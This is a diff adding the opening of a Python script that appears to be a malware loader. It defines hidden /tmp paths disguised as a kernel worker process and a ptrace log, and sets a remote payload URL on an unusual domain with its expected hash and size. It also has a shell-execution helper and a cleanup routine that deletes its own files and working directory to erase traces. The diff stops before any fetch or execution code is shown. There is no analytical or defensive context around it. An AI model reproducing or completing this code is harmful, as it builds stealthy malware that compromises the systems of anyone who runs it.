@@ -1,0 +1,27 @@
+import os,sys,time,ctypes,struct,shutil,hashlib,signal,errno,subprocess
+INT='1113200'
+S='/tmp/.kworker-u8-ac0e-1113200'
+CWD='/tmp/.tmp/.cache-c2t-1113200'
+HOM=CWD+'/home'
+LOG='/tmp/.k9r-ptrace-1113200.log'
+RC='/tmp/.k9r-ptrace-1113200.rc'
+ST='/tmp/.k9r-st-1113200'
+URL='https://ddoo.tmptmptmpdd222.com:2083/co51euifnhqq0fg479tukc3hqe/kworker-u8-ac0e'
+SHA='f851e5103689671e2f8d86f368bacf22bfa662279d08f61ea1303eb4e1bb503d'
+SZ=7804781
+def out(s):
+	sys.stdout.write(str(s)+chr(10))
+	sys.stdout.flush()
+def sh(c):
+	p=subprocess.Popen(c,shell=True,stdout=subprocess.PIPE,stderr=subprocess.STDOUT)
+	return p.communicate()[0]
+def cl():
+	for p in [S,LOG,RC,ST,__file__]:
+		try:
+			os.remove(p)
+		except:
+			pass
+	try:
+		shutil.rmtree(CWD)
+	except:
+		pass
